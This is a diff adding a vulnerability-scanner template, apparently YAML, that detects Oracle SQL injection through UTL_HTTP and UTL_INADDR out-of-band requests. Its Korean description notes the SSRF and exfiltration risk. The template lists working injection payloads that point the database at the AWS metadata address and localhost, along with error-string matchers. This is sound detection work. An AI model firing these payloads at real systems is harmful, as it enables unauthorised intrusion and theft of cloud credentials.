@@ -1,0 +1,39 @@
+id: sqli-oracle-utl-http
+
+info:
+  name: 'Oracle SQL Injection — UTL_HTTP Out-of-Band Detection'
+  severity: 'critical'
+  description: |
+    Oracle UTL_HTTP.REQUEST를 이용해 외부 서버로 HTTP 요청을 보내는
+    OOB(Out-of-Band) SQLi 탐지. 응답이 없어도 외부 요청 발생 여부로 확인.
+    SSRF 및 데이터 유출 경로로 악용 가능.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1 AND 1=UTL_HTTP.REQUEST('http://169.254.169.254/latest/meta-data/')--"
+  - "1' AND 1=UTL_HTTP.REQUEST('http://169.254.169.254/')--"
+  - "1 AND 1=UTL_HTTP.REQUEST('http://127.0.0.1:80/')--"
+  - "1 AND 1=UTL_INADDR.GET_HOST_ADDRESS('localhost')--"
+  - "1 AND 1=UTL_INADDR.GET_HOST_NAME('127.0.0.1')--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'ora-'
+      - 'oracleexception'
+      - 'utl_http'
+      - 'quoted string not properly terminated'
+
+  - type: regex
+    regex:
+      - 'ORA-\d{5}:.*UTL'
+      - '169\.254\.169\.254'   # AWS 메타데이터 서버 응답 반사
+
+  - type: status
+    status:
+      - 500
